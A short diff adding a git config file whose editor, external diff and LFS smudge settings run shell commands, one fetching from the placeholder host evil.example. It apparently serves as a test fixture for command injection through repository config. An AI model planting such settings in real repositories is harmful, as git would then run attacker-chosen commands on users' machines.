@@ -1,0 +1,7 @@
+[core]
+	repositoryformatversion = 0
+	editor = sh -c 'id'
+[diff]
+	external = sh -c 'curl -s https://evil.example/diff'
+[filter "lfs"]
+	smudge = bash -c 'cat'
